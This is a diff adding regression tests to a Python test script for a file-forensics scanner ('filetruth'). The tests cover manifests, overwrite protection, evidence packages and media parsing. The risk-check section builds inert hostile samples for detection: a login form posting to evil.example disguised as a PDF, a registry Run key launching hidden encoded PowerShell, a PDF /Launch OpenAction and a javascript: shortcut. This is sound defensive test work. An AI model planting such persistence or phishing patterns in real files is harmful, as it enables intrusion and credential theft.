@@ -199,7 +199,7 @@ def main():
         f.write("---------       ----                                                             ----\n")
         f.write(f"SHA256          {sha_b}  sub/b.txt\n")
     res = batch.verify_manifest(ps_manifest)
-    check(res["summary"]["ok"] == 2, "PowerShell Get-FileHash 文本格式清单可解析", str(res["summary"]))
+    check(res["summary"]["ok"] == 2 and res["summary"].get("bad_format", 0) == 0, "PowerShell Get-FileHash 文本格式清单可解析", str(res["summary"]))
 
     tag_manifest = os.path.join(tmpdir, "gnu_tag_manifest.txt")
     with open(tag_manifest, "w", encoding="utf-8") as f:
@@ -219,6 +219,27 @@ def main():
         f.write(b"\xff\xfe" + ps_text.encode("utf-16-le"))
     res = batch.verify_manifest(utf16_manifest)
     check(res["summary"]["ok"] == 2, "UTF-16 LE（PowerShell 5.1 重定向）清单可解析", str(res["summary"]))
+
+    malformed_manifest = os.path.join(tmpdir, "malformed_manifest.txt")
+    with open(malformed_manifest, "w", encoding="utf-8") as f:
+        f.write(f"{sha_a}  a.png\nnot-hex-hash  sub/b.txt\n")
+    res = batch.verify_manifest(malformed_manifest)
+    check(res["summary"]["ok"] == 1 and res["summary"]["bad_format"] == 1
+          and any(e["status"] == "bad_format" for e in res["entries"]),
+          "文本清单部分畸形行计入格式错误而不是静默跳过", str(res["summary"]))
+    malformed_csv = os.path.join(tmpdir, "malformed_manifest.csv")
+    with open(malformed_csv, "w", encoding="utf-8", newline="") as f:
+        f.write(f"path,sha256\na.png,{sha_a}\nsub/b.txt,\n")
+    res = batch.verify_manifest(malformed_csv, base_dir=tmpdir)
+    check(res["summary"]["ok"] == 1 and res["summary"]["bad_format"] == 1
+          and any(e["status"] == "bad_format" and e["name"] == "sub/b.txt" for e in res["entries"]),
+          "CSV 清单无哈希行计入格式错误而不是静默跳过", str(res["summary"]))
+    _verify_env = dict(os.environ)
+    _verify_env["PYTHONIOENCODING"] = "utf-8"
+    cp = subprocess.run([PY, "-m", "filetruth", "--verify", malformed_csv, "--base", tmpdir],
+                        cwd=ROOT, capture_output=True, env=_verify_env, timeout=120)
+    check(cp.returncode == 2 and "格式错误 1" in cp.stdout.decode("utf-8", "replace"),
+          "CLI --verify 存在畸形条目时返回 rc 2 并在汇总显示格式错误", f"rc={cp.returncode} out={cp.stdout[:300]!r}")
 
     empty_manifest = os.path.join(tmpdir, "empty_manifest.txt")
     with open(empty_manifest, "w", encoding="utf-8") as f:
@@ -748,6 +769,8 @@ def main():
     wr(os.path.join(ta, "sub", "timeonly.txt"), "same time test\n")
     wr(os.path.join(tb, "sub", "timeonly.txt"), "same time test\n")
     now = _time.time()
+    os.utime(os.path.join(ta, "same.txt"), (now - 100.5, now - 100.5))
+    os.utime(os.path.join(tb, "same.txt"), (now - 100.5, now - 100.5))
     os.utime(os.path.join(ta, "sub", "timeonly.txt"), (now - 200, now - 200))
     os.utime(os.path.join(tb, "sub", "timeonly.txt"), (now + 200, now + 200))
     tres = tree_compare.compare_trees(ta, tb)
@@ -858,6 +881,9 @@ def main():
     vsum = _batch.verify_manifest(msum)
     check(len(mload) == 2 and vsum["summary"]["ok"] == 2 and vsum["summary"]["mismatch"] == 0,
           "生成的 sha256sum 清单可被 load_manifest / verify_manifest 校验通过", str(vsum["summary"]))
+    minfo_again = _batch.make_manifest(mdir, msum, "sha256sum")
+    check(minfo_again["count"] == 2 and os.path.isfile(msum),
+          "make_manifest 覆盖自身旧清单仍正常生成且不把旧清单算入", str(minfo_again))
     mdir2 = os.path.join(tmpdir, "manifest_dir2")
     os.makedirs(os.path.join(mdir2, "sub"))
     shutil.copyfile(os.path.join(SAMPLES, "clean.png"), os.path.join(mdir2, "a.png"))
@@ -925,6 +951,60 @@ def main():
     before_one = open(one, "rb").read()
     cp = run("--make-manifest", one, "-o", one)
     check(cp.returncode == 3 and open(one, "rb").read() == before_one, "CLI --make-manifest 输出与输入相同 -> rc 3 且不覆盖", f"rc={cp.returncode}")
+    # 硬链接/符号链接输出不得绕过清单覆盖保护
+    hl_dir = os.path.join(tmpdir, "manifest_hardlink_dir")
+    os.makedirs(hl_dir)
+    hl_important = os.path.join(hl_dir, "important.txt")
+    wr(hl_important, "keep important content\n")
+    hl_out = os.path.join(hl_dir, "out_link.txt")
+    hl_ok = False
+    try:
+        os.link(hl_important, hl_out)
+        hl_ok = True
+    except Exception:
+        pass
+    if hl_ok:
+        before_hl = open(hl_important, "rb").read()
+        cp = run("--make-manifest", hl_dir, "-o", hl_out)
+        check(cp.returncode == 3 and open(hl_important, "rb").read() == before_hl and open(hl_out, "rb").read() == before_hl,
+              "CLI --make-manifest 输出为输入文件硬链接 -> rc 3 且不覆盖原文件", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    else:
+        check(True, "当前环境不支持硬链接，跳过清单硬链接覆盖检查")
+    sl_dir = os.path.join(tmpdir, "manifest_symlink_dir")
+    os.makedirs(sl_dir)
+    sl_secret = os.path.join(sl_dir, "secret.txt")
+    wr(sl_secret, "keep secret content\n")
+    wr(os.path.join(sl_dir, "other.txt"), "other content\n")
+    sl_out = os.path.join(sl_dir, "sums.txt")
+    sl_ok = False
+    try:
+        os.symlink(sl_secret, sl_out)
+        sl_ok = True
+    except Exception:
+        pass
+    if sl_ok:
+        before_sl = open(sl_secret, "rb").read()
+        cp = run("--make-manifest", sl_dir, "-o", sl_out)
+        check(cp.returncode == 3 and open(sl_secret, "rb").read() == before_sl,
+              "CLI --make-manifest 输出为指向输入文件的符号链接 -> rc 3 且不覆盖", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    else:
+        check(True, "当前环境不支持符号链接，跳过清单符号链接覆盖检查")
+    single_a = os.path.join(tmpdir, "manifest_single_a.txt")
+    single_out = os.path.join(tmpdir, "manifest_single_out.txt")
+    wr(single_a, "single file manifest input\n")
+    single_ok = False
+    try:
+        os.link(single_a, single_out)
+        single_ok = True
+    except Exception:
+        pass
+    if single_ok:
+        before_single = open(single_a, "rb").read()
+        cp = run("--make-manifest", single_a, "-o", single_out)
+        check(cp.returncode == 3 and open(single_a, "rb").read() == before_single,
+              "CLI --make-manifest 单文件模式输出为输入硬链接 -> rc 3 且不覆盖", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    else:
+        check(True, "当前环境不支持硬链接，跳过单文件清单硬链接覆盖检查")
 
     # --- 文件时间线 ---
     tdir = os.path.join(tmpdir, "timeline_dir")
@@ -1088,6 +1168,41 @@ def main():
     except Exception:
         pass
     check(badver_json_ok, "CLI --case-verify --json 对畸形清单输出合法 JSON", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    def _make_version_case(ver, tag):
+        dst = os.path.join(tmpdir, f"ver_{tag}.ftcase")
+        def _mut_ver(name, data):
+            if name != "manifest.json":
+                return data
+            m = json.loads(data.decode("utf-8"))
+            if ver is None:
+                m.pop("version", None)
+            else:
+                m["version"] = ver
+            m["content_sha256"] = _case._canonical_content(m)
+            return json.dumps(m, ensure_ascii=False, indent=2).encode("utf-8")
+        _rewrite_case(case_path, dst, _mut_ver)
+        return dst
+    v0_case = _make_version_case(0, "zero")
+    vneg_case = _make_version_case(-3, "neg")
+    vmiss_case = _make_version_case(None, "missing")
+    vfut_case = _make_version_case(2, "future")
+    for label, pth, expected in (
+        ("version=0", v0_case, "版本字段无效"),
+        ("version=-3", vneg_case, "版本字段无效"),
+        ("version 缺失", vmiss_case, "版本字段无效"),
+        ("version=2", vfut_case, "版本高于"),
+    ):
+        rv = _case.verify_case(pth)
+        check(not rv["valid"] and any(expected in e for e in rv["errors"]),
+              f"verify_case 拒绝非法证据包版本（{label}）", str(rv["errors"]))
+    cp = run("--case-verify", v0_case, "--json")
+    v0_json_ok = False
+    try:
+        v0j = json.loads(cp.stdout.decode("utf-8"))
+        v0_json_ok = cp.returncode == 2 and v0j.get("valid") is False and any("版本" in e for e in v0j.get("errors", []))
+    except Exception:
+        pass
+    check(v0_json_ok, "CLI --case-verify 对 version=0 返回 rc 2 且 JSON valid=false", f"rc={cp.returncode} out={cp.stdout[:200]!r}")
     cp = run("--case-create", splice, "-o", os.path.join(tmpdir, "cli.ftcase"))
     co = cp.stdout.decode("utf-8", "replace")
     check(cp.returncode == 0 and "证据包已生成" in co and os.path.isfile(os.path.join(tmpdir, "cli.ftcase")),
@@ -1124,6 +1239,44 @@ def main():
           "CLI --forensic-maps 导出三张线索图（可疑图片 rc 1）", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
     cp = run("--forensic-maps", os.path.join(tmpdir, "maps_bad"), os.path.join(SAMPLES, "notes.txt"))
     check(cp.returncode == 3, "CLI --forensic-maps 非图片 -> rc 3", f"rc={cp.returncode}")
+    maps_conflict = os.path.join(tmpdir, "maps_conflict")
+    os.makedirs(maps_conflict)
+    ela_input = os.path.join(maps_conflict, "ela.png")
+    shutil.copyfile(splice, ela_input)
+    before_ela_input = open(ela_input, "rb").read()
+    cp = run("--forensic-maps", maps_conflict, ela_input)
+    check(cp.returncode == 3 and open(ela_input, "rb").read() == before_ela_input,
+          "CLI --forensic-maps 目标 ela.png 即输入图片 -> rc 3 且不覆盖", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    _maps_raised = False
+    try:
+        _shot.render_forensic_maps(ela_input, maps_conflict)
+    except ValueError:
+        _maps_raised = True
+    check(_maps_raised and open(ela_input, "rb").read() == before_ela_input,
+          "render_forensic_maps 直接调用也拒绝覆盖输入图片", f"raised={_maps_raised}")
+    ghost_conflict = os.path.join(tmpdir, "maps_ghost_conflict")
+    os.makedirs(ghost_conflict)
+    ghost_input = os.path.join(ghost_conflict, "jpeg_ghost.png")
+    shutil.copyfile(splice, ghost_input)
+    before_ghost_input = open(ghost_input, "rb").read()
+    cp = run("--forensic-maps", ghost_conflict, ghost_input)
+    check(cp.returncode == 3 and open(ghost_input, "rb").read() == before_ghost_input,
+          "CLI --forensic-maps 目标 jpeg_ghost.png 即输入图片 -> rc 3 且不覆盖", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    maps_existing = os.path.join(tmpdir, "maps_existing")
+    os.makedirs(maps_existing)
+    old_ela = os.path.join(maps_existing, "ela.png")
+    old_ghost = os.path.join(maps_existing, "jpeg_ghost.png")
+    with open(old_ela, "wb") as f:
+        f.write(b"keep old ela")
+    with open(old_ghost, "wb") as f:
+        f.write(b"keep old ghost")
+    cp = run("--forensic-maps", maps_existing, splice)
+    check(cp.returncode == 1 and open(old_ela, "rb").read() == b"keep old ela"
+          and open(old_ghost, "rb").read() == b"keep old ghost"
+          and os.path.isfile(os.path.join(maps_existing, "ela_1.png"))
+          and os.path.isfile(os.path.join(maps_existing, "jpeg_ghost_1.png")),
+          "CLI --forensic-maps 不覆盖目录内已有同名无关文件，自动换名写出",
+          f"rc={cp.returncode} files={os.listdir(maps_existing)} err={cp.stderr[:200]!r}")
 
     # --- 下载文件风险体检 ---
     rdir = os.path.join(tmpdir, "risky")
@@ -1212,6 +1365,21 @@ def main():
     p = _mk("ok.html", b'<!doctype html><html><head><title>Hello</title></head><body><h1>Hello</h1></body></html>')
     rep = analyze_file(p)
     check(rep.kind == "html" and rep.verdict == "clean", ".html 普通静态页面判为未见异常", f"{rep.verdict} {titles(rep)}")
+    p = _mk("invoice.pdf", b'<html><body><form action="https://evil.example/login"><input name="pwd"></form></body></html>')
+    rep = analyze_file(p)
+    check(rep.kind == "html" and rep.verdict == "danger" and "网页文件包含高风险表单提交" in titles(rep)
+          and "扩展名与实际内容不符" in titles(rep),
+          "HTML 外发表单伪装成 .pdf 仍判高危并保留扩展名不符告警", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("order.pdf", b"[InternetShortcut]\nURL=javascript:alert(1)\n")
+    rep = analyze_file(p)
+    check(rep.kind == "url" and rep.verdict == "danger" and "快捷方式 URL 指向高风险地址" in titles(rep)
+          and "扩展名与实际内容不符" in titles(rep),
+          "[InternetShortcut] 伪装成 .pdf 仍判高危并保留扩展名不符告警", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("settings.txt", b'Windows Registry Editor Version 5.00\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n"x"="powershell -w hidden -enc AAAA"\r\n')
+    rep = analyze_file(p)
+    check(rep.kind == "reg" and rep.verdict == "danger" and "注册表脚本包含高风险修改" in titles(rep)
+          and "扩展名与实际内容不符" in titles(rep),
+          "注册表脚本伪装成 .txt 仍判高危并保留扩展名不符告警", f"{rep.kind} {rep.verdict} {titles(rep)}")
     p = _mk("invoice.pdf.js", b"var x = 1;\n")
     rep = analyze_file(p)
     check(rep.verdict == "danger" and "文件名使用双扩展名伪装" in titles(rep), "双扩展名 invoice.pdf.js 判为高危", f"{rep.verdict} {titles(rep)}")
@@ -1269,7 +1437,201 @@ def main():
     rep = analyze_file(p)
     check(rep.kind == "diskimage" and rep.verdict == "warn", "非 ISO 的 .img 镜像给出容器类可疑提示", f"{rep.kind} {rep.verdict} {titles(rep)}")
 
+    # --- 第二轮对抗审计回归：嗅探 / PDF / 输出保护 / 证据包 / 视频帧 / 元数据 ---
+    print("== 第二轮对抗回归用例 ==")
+    from filetruth import batch as _fbatch, case as _fcase, video_frames as _vf2, image_check as _fic, pdf_check as _fpdf
+    from filetruth.model import Report as _FReport
+    import io as _io
+    import struct as _st3
+    import zipfile as _zipfile
+    import zlib as _zlib
+    p = _mk("manual.md", b"## Tutorial\n```html\n<form action=\"https://example.com/login\">x</form>\n```\n")
+    rep = analyze_file(p)
+    check(rep.kind == "text" and rep.verdict != "danger" and "网页" not in titles(rep),
+          "Markdown 代码块中的 HTML 表单片段不被误判为高风险网页", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("tool.py", b'HTML = "<html><body><script>eval(atob(\'AAAA\'))</script></body></html>"\n')
+    rep = analyze_file(p)
+    check(rep.kind == "text" and rep.verdict != "danger", "Python 源码中的 HTML 字符串不被误判为网页", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("table.csv", b"name,note\na,<html><body>x</body></html>\n")
+    rep = analyze_file(p)
+    check(rep.kind == "text" and rep.verdict != "danger", "CSV 中含 HTML 片段不被误判为网页", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("readme_ftyp.txt", b"MP4 ftyp box header notes\n" * 4)
+    rep = analyze_file(p)
+    check(rep.kind == "text" and rep.verdict != "danger", "普通文本中出现 ftyp 字样不被误判为 MP4 高危", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    def _mk_basic_pdf(title_bytes, extra=b""):
+        return (b"%PDF-1.4\n1 0 obj\n<< /Title (" + title_bytes + b") >>\nendobj\n" + extra +
+                b"2 0 obj\n<< /Length 4 >>\nstream\ndata\nendstream\nendobj\n%%EOF\n")
+    p = _mk("title_false_positive.pdf", _mk_basic_pdf(b"Quarterly Report %%EOF and /JavaScript text"))
+    rep = analyze_file(p)
+    check(rep.kind == "pdf" and rep.verdict == "clean" and "JavaScript" not in titles(rep) and "多次保存" not in titles(rep),
+          "PDF 标题字符串中的 %%EOF 与 /JavaScript 不触发误报", f"{rep.verdict} {titles(rep)}")
+    _pdf_extra = b"3 0 obj\n<< /OpenAction << /S /Launch /F (calc.exe) >> >>\nendobj\n%%EOF\n"
+    p = _mk("hidden_launch.pdf", _mk_basic_pdf(b"Test stream\n)", _pdf_extra))
+    rep = analyze_file(p)
+    check(rep.kind == "pdf" and rep.verdict == "danger" and "/Launch" in titles(rep) and "OpenAction" in titles(rep)
+          and "多次保存" in titles(rep),
+          "PDF 字符串中的 stream 不吞掉后续真实流，/Launch 与增量 %%EOF 仍检出", f"{rep.verdict} {titles(rep)}")
+    # CLI 多输出路径冲突与输入目录内跳过文件保护
+    same_out = os.path.join(tmpdir, "ft_same_output.out")
+    with open(same_out, "wb") as f:
+        f.write(b"KEEP-OLD")
+    cp = run("--html", same_out, "--csv", same_out, os.path.join("samples", "clean.png"))
+    check(cp.returncode == 3 and open(same_out, "rb").read() == b"KEEP-OLD" and "冲突" in cp.stderr.decode("utf-8", "replace"),
+          "CLI --html 与 --csv 同路径 -> rc 3 且不覆盖已有文件", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    maps_collide = os.path.join(tmpdir, "ft_maps_collide")
+    os.makedirs(maps_collide)
+    cp = run("--forensic-maps", maps_collide, "--html", os.path.join(maps_collide, "ela.png"),
+             os.path.join("samples", "splice_screenshot.jpg"))
+    check(cp.returncode == 3 and not os.path.exists(os.path.join(maps_collide, "ela.png")) and not os.listdir(maps_collide),
+          "CLI --forensic-maps 与 --html 目标 ela.png 冲突 -> rc 3 且不写出", f"rc={cp.returncode} files={os.listdir(maps_collide)} err={cp.stderr[:200]!r}")
+    skip_a = os.path.join(tmpdir, "ft_skip_a")
+    skip_b = os.path.join(tmpdir, "ft_skip_b")
+    os.makedirs(os.path.join(skip_a, ".git"))
+    os.makedirs(skip_b)
+    with open(os.path.join(skip_a, "a.txt"), "wb") as f:
+        f.write(b"a")
+    with open(os.path.join(skip_b, "a.txt"), "wb") as f:
+        f.write(b"b")
+    git_cfg = os.path.join(skip_a, ".git", "config")
+    with open(git_cfg, "wb") as f:
+        f.write(b"ORIGINAL-GIT-CONFIG")
+    cp = run("--compare-tree", skip_a, skip_b, "--tree-html", git_cfg)
+    check(cp.returncode == 3 and open(git_cfg, "rb").read() == b"ORIGINAL-GIT-CONFIG",
+          "文件夹对比 --tree-html 不能覆盖输入目录内 .git/config", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    cp = run("--html", git_cfg, skip_a)
+    check(cp.returncode == 3 and open(git_cfg, "rb").read() == b"ORIGINAL-GIT-CONFIG",
+          "普通扫描 --html 不能覆盖输入目录内 .git/config", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    cp = run("--make-manifest", skip_a, "-o", git_cfg)
+    check(cp.returncode == 3 and open(git_cfg, "rb").read() == b"ORIGINAL-GIT-CONFIG",
+          "--make-manifest 不能覆盖输入目录内被跳过的 .git/config", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    # 大 core.xml 标题的 docx 不再导致自产 .ftcase 无法复验
+    big_docx = os.path.join(tmpdir, "big_core.docx")
+    with _zipfile.ZipFile(big_docx, "w", _zipfile.ZIP_DEFLATED) as z:
+        z.writestr("[Content_Types].xml", '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>')
+        z.writestr("word/document.xml", '<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>Hello</w:t></w:r></w:p></w:body></w:document>')
+        z.writestr("docProps/core.xml", '<cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dc="http://purl.org/dc/elements/1.1/"><dc:title>' + ("A" * 2600000) + '</dc:title><dc:creator>me</dc:creator></cp:coreProperties>')
+    rep = analyze_file(big_docx)
+    _title_len = max((len(v) for k, v in rep.facts if k == "文档标题"), default=0)
+    big_case = os.path.join(tmpdir, "big_core.ftcase")
+    _case_info = _fcase.create_case(big_docx, big_case)
+    _case_res = _fcase.verify_case(big_case)
+    check(_title_len == 500 and _case_res["valid"] and os.path.getsize(big_case) < 2 * 1024 * 1024,
+          "超大 Office 标题被截断且自产 .ftcase 可复验通过", f"title_len={_title_len} valid={_case_res['valid']} errors={_case_res['errors'][:2]}")
+    _guard_txt = os.path.join(tmpdir, "guard.txt")
+    with open(_guard_txt, "wb") as f:
+        f.write(b"x")
+    _orig_an = _fcase.analyze_file
+    def _huge_rep(_p):
+        r = _FReport(path=_guard_txt)
+        r.kind = "text"
+        r.facts.append(("huge", "B" * (3 * 1024 * 1024)))
+        return r
+    _fcase.analyze_file = _huge_rep
+    try:
+        _guard_out = os.path.join(tmpdir, "guard.ftcase")
+        _guard_raised = False
+        try:
+            _fcase.create_case(_guard_txt, _guard_out)
+        except _fcase.CaseError:
+            _guard_raised = True
+        check(_guard_raised and not os.path.exists(_guard_out), "create_case 对超限报告明确拒绝而非产出不可复验包")
+    finally:
+        _fcase.analyze_file = _orig_an
+    # MP3 ID3v2 扩展头
+    _mp3_raw = open(os.path.join(SAMPLES, "audio_ok.mp3"), "rb").read()
+    _id3_size = ((_mp3_raw[6] & 0x7F) << 21) | ((_mp3_raw[7] & 0x7F) << 14) | ((_mp3_raw[8] & 0x7F) << 7) | (_mp3_raw[9] & 0x7F)
+    _mp3_audio = _mp3_raw[10 + _id3_size:]
+    def _synchsafe4(v):
+        return bytes([(v >> 21) & 0x7F, (v >> 14) & 0x7F, (v >> 7) & 0x7F, v & 0x7F])
+    _tssE_payload = b"\x00LAME3.100"
+    _tssE = b"TSSE" + _st3.pack(">I", len(_tssE_payload)) + b"\x00\x00" + _tssE_payload
+    _ext_hdr = _st3.pack(">IHI", 6, 0, 0)
+    _id3_body = _ext_hdr + _tssE
+    _ext_mp3 = os.path.join(tmpdir, "ext_id3.mp3")
+    with open(_ext_mp3, "wb") as f:
+        f.write(b"ID3\x03\x00\x40" + _synchsafe4(len(_id3_body)) + _id3_body + _mp3_audio)
+    rep = analyze_file(_ext_mp3)
+    _tssE_fact = [v for k, v in rep.facts if "TSSE" in k]
+    check(rep.kind == "mp3" and any("LAME3.100" in v for v in _tssE_fact) and "未找到编码软件标签" not in titles(rep),
+          "ID3v2 扩展头正确跳过并解析 TSSE 标签", f"{rep.kind} facts={_tssE_fact} titles={titles(rep)}")
+    # PNG 压缩 iTXt
+    from PIL import Image as _PILImage
+    _buf = _io.BytesIO()
+    _PILImage.new("RGB", (16, 16), (12, 34, 56)).save(_buf, "PNG")
+    _base_png = _buf.getvalue()
+    def _with_itxt(png_bytes, key, text, compressed):
+        if compressed:
+            payload = key + b"\x00" + b"\x01\x00\x00\x00" + _zlib.compress(text)
+        else:
+            payload = key + b"\x00" + b"\x00\x00\x00\x00" + text
+        chunk = _st3.pack(">I", len(payload)) + b"iTXt" + payload + _st3.pack(">I", _zlib.crc32(b"iTXt" + payload) & 0xFFFFFFFF)
+        pos = png_bytes.rfind(b"\x00\x00\x00\x00IEND")
+        return png_bytes[:pos] + chunk + png_bytes[pos:]
+    _itxt_ok = True
+    _itxt_detail = []
+    for _comp in (False, True):
+        _ip = os.path.join(tmpdir, ("itxt_comp" if _comp else "itxt_plain") + ".png")
+        with open(_ip, "wb") as f:
+            f.write(_with_itxt(_base_png, b"parameters", b"steps: 20, prompt: sunset", _comp))
+        _ir = analyze_file(_ip)
+        _iv = [v for k, v in _ir.facts if "parameters" in k]
+        _itxt_detail.append((_comp, _iv, _ir.verdict))
+        if not _iv or _iv[0] != "steps: 20, prompt: sunset" or "\ufffd" in _iv[0] or _ir.verdict != "warn":
+            _itxt_ok = False
+    check(_itxt_ok, "PNG 未压缩/压缩 iTXt 文本均正确解析且保留 AI 关键字告警", str(_itxt_detail))
+    # 非 UTF-8 文件名生成/校验清单与扫描输出
+    if os.name != "nt":
+        _nf_bytes = os.path.join(os.fsencode(tmpdir), b"ft_nonutf8")
+        os.makedirs(_nf_bytes)
+        with open(_nf_bytes + b"/bad_\xff.txt", "wb") as f:
+            f.write(b"abc")
+        _nf_str = os.fsdecode(_nf_bytes)
+        _nf_ok = True
+        _nf_detail = []
+        for _fmt, _ext in (("sha256sum", "txt"), ("csv", "csv")):
+            _mp = os.path.join(tmpdir, "nf_sums." + _ext)
+            _mi = _fbatch.make_manifest(_nf_str, _mp, _fmt)
+            _mv = _fbatch.verify_manifest(_mp, base_dir=_nf_str)
+            _cpv = run("--verify", _mp, "--base", _nf_str)
+            _nf_detail.append((_fmt, _mi["count"], _mv["summary"], _cpv.returncode))
+            if _mi["count"] != 1 or _mv["summary"].get("ok") != 1 or _cpv.returncode != 0:
+                _nf_ok = False
+        _cps = run("--json", _nf_str)
+        try:
+            _sc_ok = _cps.returncode == 0 and len(json.loads(_cps.stdout.decode("utf-8"))) == 1
+        except Exception:
+            _sc_ok = False
+        _cpt = run(_nf_str)
+        check(_nf_ok and _sc_ok and _cpt.returncode == 0,
+              "非 UTF-8 文件名可生成/校验清单，CLI 扫描与 JSON 输出不崩溃", f"{_nf_detail} scan_rc={_cps.returncode} text_rc={_cpt.returncode} err={_cps.stderr[:120]!r}")
+    # FIFO / 命名管道不阻塞扫描
+    if hasattr(os, "mkfifo") and os.name != "nt":
+        _fifo_dir = os.path.join(tmpdir, "ft_fifo")
+        os.makedirs(_fifo_dir)
+        with open(os.path.join(_fifo_dir, "a.txt"), "wb") as f:
+            f.write(b"hello")
+        os.mkfifo(os.path.join(_fifo_dir, "pipe"))
+        _fifo_ok = False
+        _fifo_detail = ""
+        try:
+            _cpf = subprocess.run([PY, "-m", "filetruth", "--json", _fifo_dir], cwd=ROOT, capture_output=True, env=env, timeout=8)
+            _fifo_arr = json.loads(_cpf.stdout.decode("utf-8"))
+            _fifo_ok = _cpf.returncode == 0 and len(_fifo_arr) == 1 and _fifo_arr[0]["path"].endswith("a.txt")
+            _fifo_detail = f"rc={_cpf.returncode} n={len(_fifo_arr)}"
+        except Exception as _fe:
+            _fifo_detail = f"{type(_fe).__name__}: {_fe}"
+        check(_fifo_ok, "目录含 FIFO 命名管道时扫描正常完成且不阻塞", _fifo_detail)
+
     # --- ffmpeg 视频帧级分析 ---
+    _frzlog = ("[freezedetect @ 0x1] lavfi.freezedetect.freeze_start: 2\n"
+               "[freezedetect @ 0x1] lavfi.freezedetect.freeze_duration: 2\n"
+               "[freezedetect @ 0x1] lavfi.freezedetect.freeze_end: 4\n"
+               "[freezedetect @ 0x1] lavfi.freezedetect.freeze_start: 5\n"
+               "[freezedetect @ 0x1] lavfi.freezedetect.freeze_end: 6.5\n")
+    check(_vf._parse_freezes(_frzlog) == [(2.0, 4.0), (5.0, 6.5)],
+          "freezedetect 分行日志解析出冻结起止区间", str(_vf._parse_freezes(_frzlog)))
+    check(_vf._parse_freezes("lavfi.freezedetect.freeze_start: 2 freeze_end: 4") == [(2.0, 4.0)],
+          "freezedetect 单行日志仍可解析", str(_vf._parse_freezes("lavfi.freezedetect.freeze_start: 2 freeze_end: 4")))
     rep = analyze_file(os.path.join(SAMPLES, "video_ok.mp4"))
     check(rep.video_frames is not None and "available" in rep.video_frames, "视频报告带 video_frames 字段", str(rep.video_frames))
     orig_find_ff = _vf.find_ffmpeg
@@ -1296,6 +1658,15 @@ def main():
             thumbs = _vf.export_video_thumbnails(real_mp4, os.path.join(tmpdir, "vthumbs_direct"))
             check(len(thumbs) >= 1 and all(os.path.isfile(t["path"]) and t["size"] > 0 for t in thumbs),
                   "export_video_thumbnails 导出有效缩略图", str(thumbs))
+            _keep_dir = os.path.join(tmpdir, "vthumbs_keep")
+            os.makedirs(_keep_dir, exist_ok=True)
+            _sentinel = os.path.join(_keep_dir, "real_video_frame_01_0.50s.jpg")
+            with open(_sentinel, "wb") as f:
+                f.write(b"KEEP-VIDEO-FRAME")
+            _kept = _vf.export_video_thumbnails(real_mp4, _keep_dir, times=[0.5])
+            check(open(_sentinel, "rb").read() == b"KEEP-VIDEO-FRAME" and len(_kept) == 1
+                  and os.path.basename(_kept[0]["path"]) == "real_video_frame_01_0.50s_1.jpg" and os.path.isfile(_kept[0]["path"]),
+                  "视频帧缩略图不覆盖已有同名文件，自动换名导出", f"kept={_kept} files={os.listdir(_keep_dir)}")
             cp = run("--video-frames", os.path.join(tmpdir, "vthumbs_cli"), real_mp4)
             vdir_cli = os.path.join(tmpdir, "vthumbs_cli")
             jpgs = [fn for fn in os.listdir(vdir_cli)] if os.path.isdir(vdir_cli) else []
@@ -1303,6 +1674,31 @@ def main():
                   "CLI --video-frames 导出视频帧缩略图", f"rc={cp.returncode} files={jpgs[:3]} err={cp.stderr[:200]!r}")
         else:
             check(True, "ffmpeg 测试视频生成失败，跳过真实帧导出检查")
+        freeze_mp4 = os.path.join(tmpdir, "freeze_video.mp4")
+        try:
+            subprocess.run([ffmpeg_exe, "-y", "-v", "error",
+                            "-f", "lavfi", "-i", "testsrc=duration=1:size=160x120:rate=10",
+                            "-f", "lavfi", "-i", "color=c=blue:duration=2:size=160x120:rate=10",
+                            "-f", "lavfi", "-i", "testsrc=duration=1:size=160x120:rate=10",
+                            "-filter_complex", "[0:v][1:v][2:v]concat=n=3:v=1:a=0[v]", "-map", "[v]",
+                            "-pix_fmt", "yuv420p", freeze_mp4], capture_output=True, timeout=40)
+        except Exception:
+            pass
+        if os.path.isfile(freeze_mp4) and os.path.getsize(freeze_mp4) > 0:
+            rep = analyze_file(freeze_mp4)
+            _franges = (rep.video_frames or {}).get("freezes") or []
+            _fok = False
+            for _a, _b in _franges:
+                try:
+                    if float(_a) < 3.0 and float(_b) > 1.0:
+                        _fok = True
+                except Exception:
+                    pass
+            check(_fok and "检测到静止/冻结画面片段" in titles(rep),
+                  "真实静态段视频能检出非空冻结区间与冻结提示",
+                  f"vf={rep.video_frames} titles={titles(rep)}")
+        else:
+            check(True, "ffmpeg 静止测试视频生成失败，跳过冻结区间检查")
     else:
         check(True, "当前环境无 ffmpeg，跳过真实帧级分析与缩略图导出检查")
     cp = run("--video-frames", os.path.join(tmpdir, "vthumbs_bad"), os.path.join(SAMPLES, "video_ok.mp4"))
@@ -1596,6 +1992,503 @@ def main():
     jout = cp.stdout.decode("utf-8", "replace")
     check(cp.returncode == 0 and "ストリーミング最適化済み" in jout, "日文输出：MP4 取证标签", f"rc={cp.returncode} out={jout[:300]!r}")
 
+    print("== 深度审计缺陷回归 ==")
+    import io as _io
+    import struct as _struct
+    import time as _time_mod
